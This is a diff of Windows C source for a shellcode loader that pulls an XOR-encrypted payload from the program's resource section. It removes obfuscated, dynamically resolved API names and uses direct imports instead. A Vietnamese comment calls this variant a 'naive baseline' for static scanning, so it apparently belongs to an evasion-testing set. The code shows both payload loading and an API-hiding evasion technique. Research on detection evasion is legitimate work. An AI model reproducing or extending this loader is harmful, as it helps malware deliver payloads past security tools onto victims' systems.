@@ -13,12 +13,10 @@ void xor_decrypt_resource(unsigned char* data, size_t len, unsigned char key) {
     }
 }
 
-// Load shellcode from resource section using dynamically resolved APIs
-typedef HRSRC   (WINAPI* pfn_fr)(HMODULE, LPCSTR, LPCSTR);
-typedef HGLOBAL (WINAPI* pfn_lr)(HMODULE, HRSRC);
-typedef LPVOID  (WINAPI* pfn_lock)(HGLOBAL);
-typedef DWORD   (WINAPI* pfn_sz)(HMODULE, HRSRC);
-
+// Load shellcode from resource section — direct Win32 IAT calls.
+// SLOT_1_01 = "Resource Obfuscation ONLY": không Dynamic API Resolver,
+// các API đọc .rsrc (FindResourceA/LoadResource/LockResource/SizeofResource)
+// nằm trực tiếp trên IAT — đúng bản chất naive baseline cho static scan.
 unsigned char* load_shellcode_from_resource(PayloadContext* ctx, unsigned int resource_id, size_t* out_len) {
     HMODULE hModule = GetModuleHandle(NULL);
     if (!hModule) {
@@ -26,40 +24,25 @@ unsigned char* load_shellcode_from_resource(PayloadContext* ctx, unsigned int re
         return NULL;
     }
 
-    const unsigned char enc_fr[] = { 0x1d, 0x32, 0x35, 0x3f, 0x09, 0x3e, 0x28, 0x34, 0x2e, 0x29, 0x38, 0x3e, 0x1a };
-    const unsigned char enc_lr[] = { 0x17, 0x34, 0x3a, 0x3f, 0x09, 0x3e, 0x28, 0x34, 0x2e, 0x29, 0x38, 0x3e };
-    const unsigned char enc_lock[] = { 0x17, 0x34, 0x38, 0x30, 0x09, 0x3e, 0x28, 0x34, 0x2e, 0x29, 0x38, 0x3e };
-    const unsigned char enc_sz[] = { 0x08, 0x32, 0x21, 0x3e, 0x34, 0x3d, 0x09, 0x3e, 0x28, 0x34, 0x2e, 0x29, 0x38, 0x3e };
-
-    pfn_fr   fn_fr   = (pfn_fr)resolve_core_api(enc_fr, sizeof(enc_fr));
-    pfn_lr   fn_lr   = (pfn_lr)resolve_core_api(enc_lr, sizeof(enc_lr));
-    pfn_lock fn_lock = (pfn_lock)resolve_core_api(enc_lock, sizeof(enc_lock));
-    pfn_sz   fn_sz   = (pfn_sz)resolve_core_api(enc_sz, sizeof(enc_sz));
-
-    if (!fn_fr || !fn_lr || !fn_lock || !fn_sz) {
-        DBG("[DEBUG] Failed to dynamically resolve resource APIs\n");
-        return NULL;
-    }
-
-    HRSRC hResource = fn_fr(hModule, MAKEINTRESOURCEA(resource_id), RT_RCDATA);
+    HRSRC hResource = FindResourceA(hModule, MAKEINTRESOURCEA(resource_id), RT_RCDATA);
     if (!hResource) {
         DBG("[DEBUG] Failed to find resource ID %d\n", resource_id);
         return NULL;
     }
 
-    HGLOBAL hLoaded = fn_lr(hModule, hResource);
+    HGLOBAL hLoaded = LoadResource(hModule, hResource);
     if (!hLoaded) {
         DBG("[DEBUG] Failed to load resource\n");
         return NULL;
     }
 
-    unsigned char* pData = (unsigned char*)fn_lock(hLoaded);
+    unsigned char* pData = (unsigned char*)LockResource(hLoaded);
     if (!pData) {
         DBG("[DEBUG] Failed to lock resource\n");
         return NULL;
     }
 
-    DWORD size = fn_sz(hModule, hResource);
+    DWORD size = SizeofResource(hModule, hResource);
     if (out_len) {
         *out_len = size;
     }
